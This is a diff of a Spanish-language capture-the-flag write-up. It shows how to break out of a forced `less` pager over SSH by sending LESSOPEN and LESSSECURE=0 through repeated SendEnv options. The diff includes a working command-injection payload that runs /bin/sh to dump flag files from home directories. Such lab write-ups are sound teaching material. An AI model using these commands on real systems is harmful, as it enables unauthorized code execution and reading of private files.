@@ -88,47 +88,44 @@ explícitamente con `SendEnv`.
 > la pantalla de ayuda, así que probablemente está deshabilitado (`LESSSECURE`). Por eso el
 > camino es `LESSOPEN`, no el bang-escape.
 
-Primero un diagnóstico mínimo para confirmar que la inyección de entorno realmente llega al
-server — si funciona, en vez del texto de los búhos vas a ver la salida de `id`:
-
-```bash
-chmod 0600 bob_ecdsa
-export LESSOPEN='|/usr/bin/id #%s'
-ssh -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7
-```
-
-Si ves `uid=...(bob) gid=...`, confirmado — pasá al payload real:
-
-```bash
-export LESSOPEN='|/bin/sh -c "id; cat ~/*flag* 2>/dev/null; cat /home/*/*flag* 2>/dev/null" #%s'
-export LESSCLOSE='/bin/true'
-ssh -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7
-```
-
-Si en cambio seguís viendo "The owls are not what they seem." tal cual, la variable no está
-llegando — probar escribiendo `LESSOPEN` con doble pipe (`||` en vez de `|`, variante del
-formato que algunas versiones de `less` requieren) o revisar que `SendEnv` matchee contra
-`AcceptEnv LESS*` del lado server (puede que el patrón real sea más restrictivo que `LESS*`).
-
 > Dentro del `less` forzado solo se puede `q` (salir) o `h` (ayuda) — no hay prompt de comandos,
 > así que no se puede diagnosticar desde ahí adentro. Hay que verificar desde afuera, antes de
 > que la sesión caiga en el pager.
 
-Diagnóstico: confirmar que el cliente **realmente manda** la variable (sin esto, da igual lo que
-pruebes del lado del payload). Usamos `-T` para no quedar colgados en el pager interactivo:
+**Ojo con `-o SendEnv="A B C"` (comillas con espacios adentro) — un solo `-o` así NO se parsea
+como 3 patrones separados, hay que repetir `-o SendEnv=` una vez por variable.** Lo confirmamos
+en vivo: con el `-o` de una sola comilla no se mandaba nada (el único log que aparecía era el
+header genérico `Sending environment.`, no una línea `Sending env LESSOPEN = ...` real).
+
+También confirmado en vivo: si mandás `LESSOPEN` pero no `LESSSECURE`, el script del server
+imprime `LESSSECURE environment variable is unset. Defaulting to LESSSECURE=1` y cierra la
+conexión sin llegar a `less` — `LESSSECURE` también empieza con `LESS`, así que **también** hay
+que mandarla (en `0`) para que no te bloquee `LESSOPEN`. Ese es el "entre otras" que menciona la
+consigna.
+
+Diagnóstico — confirmar que el cliente realmente manda las 4 variables (usamos `-T` para no
+quedar colgados en el pager):
 
 ```bash
+export LESSSECURE=0
 export LESSOPEN='|/usr/bin/id #%s'
-ssh -v -T -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7 < /dev/null 2>&1 | grep -i -E "sendenv|Sending env|debug1: Authenticated"
+ssh -v -T -p 2331 -i bob_ecdsa -o SendEnv=LESSOPEN -o SendEnv=LESSCLOSE -o SendEnv=LESSPIPE -o SendEnv=LESSSECURE bob@10.168.192.7 < /dev/null 2>&1 | grep -i "sending env "
 ```
 
-- Si **no aparece ninguna línea** `Sending env LESSOPEN...`: el cliente nunca la mandó — probar
-  con `SetEnv` en vez de `SendEnv` (no depende de que la variable ya esté exportada localmente,
-  la manda directo):
-  ```bash
-  ssh -p 2331 -i bob_ecdsa -o SetEnv='LESSOPEN=|/usr/bin/id #%s' bob@10.168.192.7
-  ```
-- Si la línea **sí aparece** pero igual ves los búhos: el cliente la mandó bien, el problema está
-  del lado del server (`AcceptEnv` no matchea el nombre, o el proceso que corre `less` limpia el
-  entorno antes de ejecutarlo — en ese caso esta vía puede estar cerrada y hay que buscar otro
-  vector).
+Si ahí aparecen las líneas `Sending env LESSOPEN = ...` y `Sending env LESSSECURE = ...`, repetir
+sin `-T` (con pty) para ver si `less` muestra la salida de `id` en vez de los búhos:
+
+```bash
+export LESSSECURE=0
+export LESSOPEN='|/usr/bin/id #%s'
+ssh -p 2331 -i bob_ecdsa -o SendEnv=LESSOPEN -o SendEnv=LESSCLOSE -o SendEnv=LESSPIPE -o SendEnv=LESSSECURE bob@10.168.192.7
+```
+
+Si eso funciona, pasar al payload real:
+
+```bash
+export LESSSECURE=0
+export LESSOPEN='|/bin/sh -c "id; cat ~/*flag* 2>/dev/null; cat /home/*/*flag* 2>/dev/null" #%s'
+export LESSCLOSE='/bin/true'
+ssh -p 2331 -i bob_ecdsa -o SendEnv=LESSOPEN -o SendEnv=LESSCLOSE -o SendEnv=LESSPIPE -o SendEnv=LESSSECURE bob@10.168.192.7
+```
